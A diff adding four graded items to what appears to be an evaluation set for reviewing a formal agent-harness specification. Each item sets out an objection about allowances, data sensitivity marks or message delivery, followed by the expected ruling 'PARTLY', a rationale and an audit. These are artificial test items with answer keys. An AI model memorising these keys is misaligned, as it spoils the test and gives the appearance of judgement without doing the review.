+   "objection": "tm6 says every demand and the summary are \"bounded by the principal in advance\". Under va8 the principal often sets nothing: the attention allowance is filled from the standing profile or the shipped default, which Eukhe sets, not the principal. So either tm6 is false for every run that relies on va8, or va8's rule of asking nothing before starting breaks tm6's promise. The theorem contradicts the axiom it lists as a dependency, and the guarantee that keeps h from growing does not hold in the default path.",
+   "counterexample": "A new user with no standing profile sends one message. No attention bound was ever set by the principal. The run's demands are capped only by Eukhe's shipped default. On a literal reading of tm6, no demand of this run is 'bounded by the principal in advance'.",
+   "repair": "Reword tm6: 'bounded in advance, per run and per account, by a value the principal set on the principal channel or one filled under va8 and recorded as filled'. Make the derivation's wording ('as the principal sets or as filled under va8') the text of the statement."
+  },
+  "expected": "PARTLY",
+  "acceptable": [
+   "PARTLY"
+  ],
+  "category": "equivocation on 'bounded by the principal'",
+  "rationale": "Real: the text 'bounded by the principal in advance' has two defensible readings: a bound the principal set, or a bound held on the principal's behalf. Under the first reading the statement is false whenever va8 fills the value. The fix belongs in the statement itself. Overstated: there is no contradiction, and the guarantee does hold in the default path. tm6's own derivation step 2 says 'as the principal sets or as filled under va8', and va8 promises that a filled value is never unlimited. A bound exists in every run; only the attribution in the text is loose. So LANDS is wrong because the claim of inconsistency and of a failed guarantee fails, and FAILS is wrong because the ambiguity is real and in the text.",
+  "class": "BORDERLINE",
+  "audit": {
+   "agree": true,
+   "correct_ruling": "PARTLY",
+   "reason": "I agree with PARTLY. The statement survives once one term is made sharper. There is no contradiction and no failed guarantee.\n\n- **A bound always exists.** df5 counts attention as an allowance. va8 says an unset allowance (other than the irreversible one) is filled from the standing profile or else the shipped default, and is never unlimited or zero. So every run's demands are bounded, including the new user with no profile.\n- **The rest of the ledger already allows filled values.** tm6's own derivation step 2 says \"as the principal sets or as filled under va8\". df3 says only terms set on the principal channel \"or filled under va8\" count. ds2 records each value with its source.\n- **The wording problem is real.** The statement itself says \"bounded by the principal in advance\". Read literally, that names the principal as the one who set the bound, which is false whenever va8 fills it. The fix belongs in the statement, not only in the derivation.\n\nSo LANDS overreaches: the claimed inconsistency and the claim that the guarantee fails in the default path are both wrong. FAILS ignores a real ambiguity in the statement's text. The proposed repair is the right one.",
+   "looks_real": true
+  },
+  "kept": true,
+  "sid": "S9-Bf5c01b",
+  "version": 9
+ },
+ {
+  "objection": {
+   "ids": [
+    "ds9"
+   ],
+   "kind": "missing-spec",
+   "severity": "high",
+   "objection": "ds9 marks data in two ways only: data 'carries the sensitivity mark of its source', and unmarked data 'in the contract's scope' takes the default mark. Data that enters from outside the scope with no marked source (a web page fetched, a tool's response, a provider's reply) has no rule. So flow control is undefined for most of what an agent reads, and va7's promise that a read grant plus a send grant is not a grant to send what was read cannot be met. The design is unimplementable as written.",
+   "counterexample": "An agent fetches an internal wiki page through a granted network read. The wiki is outside the contract's file scope and declares no mark. ds9 assigns it no mark, so it can be sent through any granted destination, including a public one.",
+   "repair": "Add: 'data from a source outside the scope that declares no mark takes the default mark of the standing profile or the shipped default (private); a tool's or provider's declared contract may declare a mark for its responses.'"
+  },
+  "expected": "PARTLY",
+  "acceptable": [
+   "PARTLY"
+  ],
+  "category": "scope left open",
+  "rationale": "Real: the default-mark clause in ds9 is limited to 'data in the contract's scope', and 'the sensitivity mark of its source' says nothing about a source that has no mark. So ds9 leaves open the mark of unmarked data from outside the scope. Overstated: the design is not unimplementable, and va7 is not unmet as a whole. Marked data still propagates ('an agent that read marked data carries at least that mark'), and 'marked data leaves only through a destination granted for that mark' still holds for everything marked. The gap concerns only data from outside the scope with no declared mark, and one added clause closes it.",
+  "class": "BORDERLINE",
+  "audit": {
+   "agree": true,
+   "correct_ruling": "PARTLY",
+   "reason": "ds9 gives the default mark only to unmarked data 'in the contract's scope', and 'the mark of its source' is undefined when the source has no mark. df5 and va8 only say how the default mark's value is chosen, and tm11 only carries marks that already exist. So unmarked data from outside the scope (a fetched page, a tool's or provider's reply) has no mark, and the wiki counterexample works against va7. But the objection overstates it: marked data still propagates and leaves only through destinations granted for its mark, so ds9 is not unimplementable. One added clause (a default mark for outside sources, optionally declared by a tool's or provider's contract) repairs it. The statement survives with that missing rule made explicit, so PARTLY. FAILS is not defensible, and LANDS would fit only if one missing clause counted as making the whole statement ambiguous.",
+   "looks_real": true
+  },
+  "kept": true,
+  "sid": "S9-B5fe1ea",
+  "version": 9
+ },
+ {
+  "objection": {
+   "ids": [
+    "df5"
+   ],
+   "kind": "contradiction",
+   "severity": "medium",
+   "objection": "df5 says the shipped default has 'no unlimited and no zero value' and that the standing profile holds 'limits per kind of run'. df5 also defines an allowance as 'a counted limit', which includes the irreversible allowance. So the shipped default must give a nonzero irreversible allowance. va8 says the irreversible allowance, left unset, is none. The definition and the axiom contradict each other, and every default run would have irreversible authority nobody granted.",
+   "counterexample": "A principal with no profile starts a run. Reading df5 literally, the shipped default holds a positive irreversible allowance, because a zero value is forbidden. va8 says that allowance is none. Both cannot hold.",
+   "repair": "In df5 say that the standing profile and the shipped default hold 'limits, and allowances other than the irreversible one', and that 'no zero value' applies to those only. The irreversible allowance and grants are never in a profile."
+  },
+  "expected": "PARTLY",
+  "acceptable": [
+   "PARTLY"
+  ],
+  "category": "equivocation on 'limit' vs 'allowance'",
+  "rationale": "Real: df5 calls an allowance 'a counted limit', so whether 'limits' in the standing profile and shipped default covers allowances has two readings, and each reading causes trouble. If allowances are included, 'no zero value' clashes with va8's 'unset, they are none' for the irreversible allowance. If they are excluded, va8 and ds2 fill the attention allowance 'from the standing profile', which df5 does not say holds allowances. Overstated: no run would actually get irreversible authority. va8 explicitly carves out the irreversible allowance as authority, not budget, and ds6 says it 'starts at none'. The intended reading can be recovered, so this is a definitional ambiguity, not a real contradiction.",
+  "class": "BORDERLINE",
+  "audit": {
+   "agree": true,
+   "correct_ruling": "PARTLY",
+   "reason": "I agree with PARTLY. The tension in the text is real. df5 defines an allowance as \"a counted limit\" and lists the irreversible allowance among them. It also says the standing profile holds \"limits per kind of run\" and that the shipped default has \"no unlimited and no zero value\". Read literally, that forces a nonzero irreversible allowance, which clashes with va8 (\"unset, they are none\").\n\nReading allowances out of \"limits\" doesn't fix it. va8 and ds2 fill the attention allowance from the profile or the shipped default, and df5 would then not say those hold allowances. So either reading breaks something, and df5 needs a sharper term.\n\nThe objection overstates the harm, though. va8 is the specific rule: it calls the irreversible allowance authority, not budget, and says unset it is none. ds6 says the allowance \"starts at none\". A careful reader recovers the intended meaning, and no run actually gets irreversible authority nobody granted. That makes this a definitional ambiguity fixed by a sharper term, which is what PARTLY covers.\n\nLANDS is arguable only under the strict \"ambiguous\" clause. But the statement survives once the term is sharpened. The proposed repair also needs adjusting: it should keep the attention allowance inside the profile, not just carve out the irreversible one. FAILS can't be defended, because the wording really is inconsistent.",
+   "looks_real": true
+  },
+  "kept": true,
+  "sid": "S9-B8baca7",
+  "version": 9
+ },
+ {
+  "objection": {
+   "ids": [
+    "tm5"
+   ],
+   "kind": "invalid-inference",
+   "severity": "high",
+   "objection": "tm5 claims 'no message between them is lost or duplicated' and that agents sharing limits 'cannot... starve'. Both are derived falsely. tm10 and va6 give at most once: a message of unknown outcome is reported interrupted and relaunched only if the target deduplicates or answers. Otherwise it is never resent, so it can be lost. And starvation is excluded only for carved shares; provider quotas (pm9) are shared but not carved. The liveness theorem therefore does not follow from its dependencies.",
+   "counterexample": "(1) Agent A sends a message to sibling B. The core crashes after the start write; the outcome is unknown, and the target declares no deduplication. Under va6 the message is reported interrupted and never relaunched, so B never gets it. (2) Two sibling runs share a provider rate limit. One of them consumes the quota continuously, and the other waits indefinitely while its carved spend share is untouched.",
+   "repair": "Say 'no message is duplicated, and none is lost unrecorded: one of unknown outcome is reported interrupted (tm10)'. Limit 'cannot starve' to the shares the harness carves, and state that starvation on provider quotas is bounded only by the park bound."
+  },
+  "expected": "PARTLY",
+  "acceptable": [
+   "PARTLY"
+  ],
+  "category": "term with two readings / unstated condition",
+  "rationale": "Real: 'lost' can mean 'silently lost' or 'not delivered'. The derivation ('recorded and launched once (tm9, tm10)') supports only the first, since tm10 is at most once and va6 can stop a relaunch. 'Cannot starve' is derived only from carving ('Each agent's share is carved from its parent's'), which does not cover provider quotas, outside the principal's control (df5, pm9). Overstated: the theorem is not false as a whole. Every wait still has an exit, and 'a run that cannot advance ends or parks with its cause in status', so a quota-starved run parks within a bound rather than hanging. An interrupted message is recorded and reported, not lost unseen. The core liveness claim stands; two clauses need narrowing.",
+  "class": "BORDERLINE",
+  "audit": {
+   "agree": true,
+   "correct_ruling": "PARTLY",
+   "reason": "I agree with PARTLY. The objection is right about both clauses, but the theorem as a whole survives.\n\n**\"No message lost.\"** tm5 derives this from \"recorded and launched once (tm9, tm10)\". tm10 gives at most once, and va6 forbids relaunching a message of unknown outcome unless the target deduplicates by a key or answers authoritatively. The ledger never says that internal mailboxes between agents meet either condition. So all that follows is \"not lost unrecorded\": the message is reported interrupted, which is the objection's repair.\n\n**\"Cannot starve.\"** The derivation covers only shares carved from the parent (tm11). df5 calls a provider quota \"a limit a provider sets\", outside the principal's control, and pm9 makes such quotas shared. That puts provider quotas inside \"agents sharing limits\", yet nothing carves them. The starvation claim is therefore unsupported for them.\n\n**Why not LANDS.** Every wait still has an exit, and \"a run that cannot advance ends or parks with its cause in status\" with a bounded park. A run starved of provider quota parks within a bound, and the interrupted message is recorded rather than lost unseen. The fix narrows two clauses rather than voiding the theorem.\n\n**Why not FAILS.** No other statement answers the gap.",
+   "looks_real": true
+  },
+  "kept": true,
+  "sid": "S9-Ba283b5",
+  "version": 9
+ }
+]
